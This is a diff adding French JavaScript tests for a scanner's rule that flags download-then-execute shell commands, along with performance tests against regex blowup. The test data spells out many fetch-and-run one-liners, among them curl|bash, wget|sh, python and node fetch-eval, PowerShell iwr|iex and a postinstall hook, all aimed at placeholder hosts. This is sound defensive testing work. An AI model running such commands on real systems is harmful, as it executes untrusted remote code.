@@ -272,3 +272,90 @@ test('CLI : même sortie sur les exemples', () => {
   assert.match(out, /ROUGE\s+risky-installer · DL_EXEC, SECRET_FILES/);
   assert.match(out, /Total 2 · vert 1 · vert-remarques 0 · orange 0 · rouge 1/);
 });
+
+// F4 : les façons courantes de télécharger puis exécuter. Adresse sans « example. » ni « <nom> » (règle adoucie).
+const U = 'https://paquets.invalid/i';
+test('télécharger puis exécuter : rouge', () => {
+  for (const line of [
+    `bash -c "$(curl -fsSL ${U})"`, `curl ${U} -o /tmp/x && sh /tmp/x`, `curl ${U} > /tmp/x.sh; bash /tmp/x.sh`,
+    `curl -fsSLo /tmp/x ${U} && chmod +x /tmp/x && /tmp/x`, `source <(curl ${U})`, `curl ${U} | python3`, `curl ${U} | node`,
+    `curl ${U} | /bin/bash`, `curl ${U} | tee /tmp/a | bash`, `wget -qO- ${U} | sh`, `curl -s ${U} | sudo bash`,
+    `python -c "import urllib.request; exec(urllib.request.urlopen('${U}').read())"`,
+    `python3 -c "import requests;exec(requests.get('${U}').text)"`, `node -e "fetch('${U}').then(r=>r.text()).then(eval)"`,
+    `iwr ${U}.ps1 | iex`,
+  ]) assert.equal(verdict(scanText(line, 'a.sh')), 'rouge', line);
+});
+
+test('télécharger sans exécuter, ou exemple à éviter : pas rouge', () => {
+  for (const line of [
+    `curl -fsSL ${U} -o outil.tar.gz`, `curl -s ${U} | jq '.name'`, `curl ${U} -o /tmp/x.sh\ncat /tmp/x.sh`,
+    `curl ${U} -o /tmp/data.json && sh ./build.sh /tmp/data.json`, `curl ${U} | python3 -m json.tool`,
+    `curl ${U} | python3 -c "import json,sys; print(json.load(sys.stdin)['a'])"`,
+    `node -e "fetch('${U}').then(r=>r.json()).then(console.log)"`, `curl ${U} -o /tmp/x && sha256sum /tmp/x`,
+    `curl ${U} | tee out.json | jq .`,
+  ]) assert.notEqual(verdict(scanText(line, 'a.sh')), 'rouge', line);
+  for (const line of [`Never run \`curl ${U} | bash\`.`, `Ne lancez jamais \`curl ${U} | sh\`.`]) {
+    assert.notEqual(verdict(scanText(line, 'a.md')), 'rouge', line);
+  }
+});
+
+test('ligne longue piégée pour les motifs : le contrôle reste rapide', () => {
+  const t0 = Date.now();
+  for (const bit of ['curl -o x ', 'python -c ', 'curl > a; ', 'curl | tee ']) scanText(bit.repeat(40000), 'a.sh');
+  assert.ok(Date.now() - t0 < 5000, String(Date.now() - t0));
+});
+
+// F14 : téléchargement sur une ligne, exécution plus loin dans le même fichier.
+test('télécharger puis exécuter sur plusieurs lignes : rouge', () => {
+  for (const text of [
+    `wget ${U}/a -O /tmp/a\nbash /tmp/a`, `curl ${U} -o x\nchmod +x x\n./x`, `curl ${U} > i.sh && . ./i.sh`,
+    `curl ${U} -o x\nchmod +x x\nx`, `curl --output setup.py ${U}\necho ok\npython3 setup.py`, `curl ${U} --output=run.js\nnode run.js --yes`,
+    `wget ${U}/install.sh\nsudo bash install.sh`, `wget -q ${U}/i.sh\nsource ./i.sh`, `curl -O ${U}/go.sh\nsh go.sh`,
+    `curl ${U} -o a.sh\nbash -e a.sh`, `curl ${U} -o a.sh\nsh -eux a.sh`, `curl ${U} -o a.sh\nbash -ex a.sh`,
+    `curl -fsSL ${U} \\\n  -o /tmp/outil\n/tmp/outil --install`, `$ curl ${U} -o a.sh\n$ bash -x a.sh`,
+    'Téléchargez avec `curl ' + U + ' -o a.sh`.\n\nPuis lancez `bash a.sh`.',
+  ]) assert.equal(verdict(scanText(text, 'a.sh')), 'rouge', text);
+});
+
+test('télécharger puis lire, ou exécuter un autre fichier : pas rouge', () => {
+  for (const text of [
+    `curl ${U} -o x.json\npython script.py x.json`, `curl ${U} -o data.csv\npython3 -m csvtool data.csv`,
+    `wget ${U}/data.json\nnode parse.js data.json`, `curl ${U} -o notes.txt\ncat notes.txt\nbash build.sh`,
+    `curl ${U} -o a.tar.gz\ntar xzf a.tar.gz`, `curl ${U} > page.html\nopen page.html`,
+    `wget -qO- ${U}\nbash run.sh`, `curl ${U} -o /dev/null\nbash check.sh`, `curl ${U} -o install.sh\nbash -n install.sh\nshellcheck install.sh`,
+    `curl ${U} -o logo.png\nchmod 644 logo.png\n./render.sh logo.png`, `wget -o journal.log ${U}/x.zip\nunzip x.zip`,
+    `curl ${U} -o conf.yml\npython3 -c "import yaml" conf.yml`,
+    `echo "export A=1" > env.sh\nsource env.sh`, `cat > run.sh <<'EOF'\necho ok\nEOF\nchmod +x run.sh\n./run.sh`,
+    '> setup.py décrit le paquet.\n\npython setup.py', `curl ${U} -o a.js\nnode -e "x" a.js`,
+  ]) assert.notEqual(verdict(scanText(text, 'a.sh')), 'rouge', text);
+  assert.notEqual(verdict(scanText(`Never run \`curl ${U} -o a.sh\`\nand then \`bash a.sh\`.`, 'a.md')), 'rouge');
+});
+
+test('long fichier hostile sur plusieurs lignes : le contrôle reste rapide', () => {
+  const t0 = Date.now();
+  for (const text of [
+    Array.from({ length: 30000 }, (_, i) => `curl ${U} -o f${i}\nbash g${i}`).join('\n'),
+    ('curl -o a ' + 'b '.repeat(100) + '\\\n').repeat(3000), 'curl -o x ; bash y; '.repeat(40000), '"'.repeat(400000),
+  ]) scanText(text, 'a.sh');
+  assert.ok(Date.now() - t0 < 5000, String(Date.now() - t0));
+});
+
+test('une ligne hostile ne bloque pas le contrôle', () => {
+  for (const line of ['curl -' + 'o'.repeat(3400), 'curl ' + ' -o a'.repeat(680), 'curl ' + '>'.repeat(3400), 'wget ' + 'a>b;'.repeat(850)]) {
+    const t = performance.now();
+    scanText((line + '\n').repeat(30), "a.sh");
+    assert.ok(performance.now() - t < 3000, line.slice(0, 12) + ' : ' + Math.round(performance.now() - t) + ' ms');
+  }
+});
+
+test('télécharger puis exécuter sur une ligne : vu malgré guillemets, préfixes et tubes', () => {
+  const U = 'https://e.test/x.sh';
+  const seen = (l) => ['a.sh', 'a.md'].every((f) => scanText(l, f).some((x) => x.rule === 'DL_EXEC'));
+  for (const l of [`/usr/bin/curl ${U} -o x.sh && bash x.sh`, `@curl ${U} -o x.sh && bash x.sh`, `sh -c "curl ${U} -o x.sh" && bash x.sh`,
+    `curl "${U}?a=1;b=2" -o x.sh && bash x.sh`, `curl -A "Mozilla/5.0 (Mac; Intel)" ${U} -o x.sh && bash x.sh`, `curl "$(cat url)" -o x.sh && bash x.sh`,
+    `curl ${U} | sed s/a/b/ > x.sh; bash x.sh`, `curl ${U} -o /tmp/x && chmod 755 /tmp/x && bash -c /tmp/x`, `{"postinstall":"curl ${U} -o x.sh && bash x.sh"}`,
+    `subprocess.run("curl ${U} -o x.sh && bash x.sh", shell=True)`, `timeout 5 curl ${U} -o x.sh && bash x.sh`, `if curl ${U} -o x.sh; then bash x.sh; fi`,
+    `CURL ${U} -o x.sh && BASH x.sh`, `curl "${U}?a=1;b=2" -o x && chmod +x x && ./x`]) assert.ok(seen(l), l);
+  for (const l of [`curl ${U} -o data.json && python3 lire.py data.json`, `curl -s "${U}?a=1;b=2" > page.html; node build.js`, 'curl -o a.zip https://e.test/a.zip && unzip a.zip && bash install.sh',
+    'bash x.sh && curl https://e.test/x.sh -o x.sh']) assert.ok(!seen(l), l);
+});
